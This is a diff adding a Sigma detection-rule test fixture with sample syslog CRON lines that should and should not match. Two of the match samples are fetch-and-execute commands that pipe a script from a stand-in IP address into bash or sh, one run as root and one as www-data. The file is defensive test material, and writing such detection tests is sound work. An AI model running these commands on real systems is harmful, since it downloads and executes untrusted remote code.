@@ -1,0 +1,7 @@
+sigma_id: 7c7ce8f5-092b-42a7-8f0d-183d7646ae29
+match:
+  - 'Dec 14 10:05:01 target01 CRON[1555]: (root) CMD (curl -s http://203.0.113.5/beacon.sh | bash)'
+  - 'Dec 14 10:06:01 target01 CRON[1556]: (www-data) CMD (wget -qO- http://203.0.113.5/u|sh)'
+no_match:
+  - 'Dec 14 10:07:01 target01 CRON[1557]: (root) CMD (curl -s https://example.com/health > /dev/null)'
+  - 'Dec 14 10:08:01 target01 CRON[1558]: (root) CMD (/usr/local/bin/backup.sh | logger)'
